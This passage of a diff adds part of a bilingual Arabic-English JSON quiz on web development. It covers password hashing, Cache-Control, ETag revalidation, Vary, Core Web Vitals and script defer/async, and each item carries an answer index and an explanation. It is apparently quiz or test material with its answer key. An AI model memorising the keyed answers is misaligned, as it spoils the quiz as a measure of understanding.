+          "ar": "Argon2id أو bcrypt مع salt لكل مستخدم",
+          "en": "Argon2id or bcrypt with a per-user salt"
+        },
+        {
+          "ar": "MD5 مرتين",
+          "en": "MD5 applied twice"
+        }
+      ],
+      "answer": 2,
+      "explanation": {
+        "ar": "لازم hash بطيء ومصمم للباسوردات. SHA-256 سريع جدًا للـ brute force حتى مع salt، والـ encryption قابل يترجع.",
+        "en": "You need a slow hash designed for passwords. SHA-256 is too fast to resist brute force even with a salt, and encryption is reversible."
+      }
+    },
+    {
+      "id": "http-q19",
+      "question": {
+        "ar": "`Cache-Control: no-cache` معناها إيه؟",
+        "en": "What does `Cache-Control: no-cache` mean?"
+      },
+      "options": [
+        {
+          "ar": "ممنوع تخزن الرد خالص",
+          "en": "Never store the response"
+        },
+        {
+          "ar": "خزّن الرد بس لازم تعمل revalidate مع السيرفر قبل ما تستخدمه",
+          "en": "Store it, but revalidate with the server before each use"
+        },
+        {
+          "ar": "خزّنه سنة كاملة",
+          "en": "Cache it for a full year"
+        },
+        {
+          "ar": "الـ CDN بس يخزنه",
+          "en": "Only the CDN may store it"
+        }
+      ],
+      "answer": 1,
+      "explanation": {
+        "ar": "`no-cache` بيسمح بالتخزين مع revalidation كل مرة (ممكن 304). اللي بيمنع التخزين هو `no-store`.",
+        "en": "`no-cache` allows storing with revalidation each time (possibly a 304). `no-store` is the one that forbids storing."
+      }
+    },
+    {
+      "id": "http-q20",
+      "question": {
+        "ar": "ملف JS اسمه فيه content hash (`app.3f9a.js`). أنسب Cache-Control؟",
+        "en": "A JS file has a content hash in its name (`app.3f9a.js`). Best Cache-Control?"
+      },
+      "options": [
+        {
+          "ar": "`no-store`",
+          "en": "`no-store`"
+        },
+        {
+          "ar": "`no-cache`",
+          "en": "`no-cache`"
+        },
+        {
+          "ar": "`private, max-age=0`",
+          "en": "`private, max-age=0`"
+        },
+        {
+          "ar": "`public, max-age=31536000, immutable`",
+          "en": "`public, max-age=31536000, immutable`"
+        }
+      ],
+      "answer": 3,
+      "explanation": {
+        "ar": "أي تغيير في المحتوى بيغير اسم الملف، فالملف القديم عمره ما هيتغير ويتخزن سنة من غير revalidation.",
+        "en": "Any content change produces a new filename, so this file never changes and can be cached for a year without revalidation."
+      }
+    },
+    {
+      "id": "http-q21",
+      "question": {
+        "ar": "المتصفح بعت `If-None-Match` والمحتوى ماتغيرش. السيرفر يرد بإيه؟",
+        "en": "The browser sent `If-None-Match` and the content is unchanged. What does the server return?"
+      },
+      "options": [
+        {
+          "ar": "`304 Not Modified` من غير body",
+          "en": "`304 Not Modified` with no body"
+        },
+        {
+          "ar": "`200 OK` بنفس الـ body",
+          "en": "`200 OK` with the same body"
+        },
+        {
+          "ar": "`412 Precondition Failed`",
+          "en": "`412 Precondition Failed`"
+        },
+        {
+          "ar": "`204 No Content`",
+          "en": "`204 No Content`"
+        }
+      ],
+      "answer": 0,
+      "explanation": {
+        "ar": "الـ ETag مطابق فالمتصفح يستخدم النسخة اللي عنده. الـ 412 بتيجي مع `If-Match` لما الـ version مش مطابقة.",
+        "en": "The ETag matches, so the browser reuses its copy. 412 comes from `If-Match` when versions do not match."
+      }
+    },
+    {
+      "id": "http-q22",
+      "question": {
+        "ar": "ليه بنحط `Vary: Accept-Encoding` في الرد؟",
+        "en": "Why do we send `Vary: Accept-Encoding` in a response?"
+      },
+      "options": [
+        {
+          "ar": "عشان نجبر المتصفح يضغط الطلب",
+          "en": "To force the browser to compress the request"
+        },
+        {
+          "ar": "عشان نمنع الـ caching خالص",
+          "en": "To disable caching entirely"
+        },
+        {
+          "ar": "عشان الـ cache يخزن نسخة منفصلة لكل encoding وميبعتش Brotli لـ client مبيدعمهوش",
+          "en": "So caches keep a separate copy per encoding and never send Brotli to a client that cannot decode it"
+        },
+        {
+          "ar": "عشان نقلل حجم الـ headers",
+          "en": "To reduce header size"
+        }
+      ],
+      "answer": 2,
+      "explanation": {
+        "ar": "`Vary` بيقول للـ caches إن الرد بيختلف حسب الـ header ده، فالـ cache key بيضم قيمته.",
+        "en": "`Vary` tells caches the response depends on that header, so its value becomes part of the cache key."
+      }
+    },
+    {
+      "id": "http-q23",
+      "question": {
+        "ar": "أنهي من دول Core Web Vital بيقيس سرعة استجابة الصفحة للتفاعل؟",
+        "en": "Which Core Web Vital measures how quickly the page responds to interactions?"
+      },
+      "options": [
+        {
+          "ar": "LCP",
+          "en": "LCP"
+        },
+        {
+          "ar": "CLS",
+          "en": "CLS"
+        },
+        {
+          "ar": "TTFB",
+          "en": "TTFB"
+        },
+        {
+          "ar": "INP",
+          "en": "INP"
+        }
+      ],
+      "answer": 3,
+      "explanation": {
+        "ar": "INP (Interaction to Next Paint) حل محل FID في 2024. LCP للتحميل، CLS لثبات الـ layout، و TTFB مش Core Web Vital.",
+        "en": "INP (Interaction to Next Paint) replaced FID in 2024. LCP is loading, CLS is layout stability, and TTFB is not a Core Web Vital."
+      }
+    },
+    {
+      "id": "http-q24",
+      "question": {
+        "ar": "إيه الفرق بين `<script defer>` و `<script async>`؟",
+        "en": "What is the difference between `<script defer>` and `<script async>`?"
+      },
+      "options": [
+        {
+          "ar": "`defer` بيوقف الـ parsing و `async` لا",
+          "en": "`defer` blocks parsing and `async` does not"
+        },
+        {
+          "ar": "`defer` بيتنفذ بعد الـ parsing بالترتيب، و `async` أول ما يتحمل من غير ترتيب",
+          "en": "`defer` runs after parsing in order; `async` runs as soon as it loads, unordered"
+        },
+        {
+          "ar": "الاتنين بيتنفذوا قبل الـ HTML parsing",
+          "en": "Both run before HTML parsing"
+        },
+        {
+          "ar": "`async` بس للـ modules",
+          "en": "`async` is only for modules"
+        }
+      ],
+      "answer": 1,
+      "explanation": {
+        "ar": "الاتنين بيتحملوا بالتوازي. `defer` مناسب للـ app code اللي محتاج DOM وترتيب، و `async` للـ scripts المستقلة زي analytics.",
+        "en": "Both download in parallel. `defer` suits app code that needs the DOM and ordering; `async` suits independent scripts like analytics."
+      }
+    }
+  ]
+}
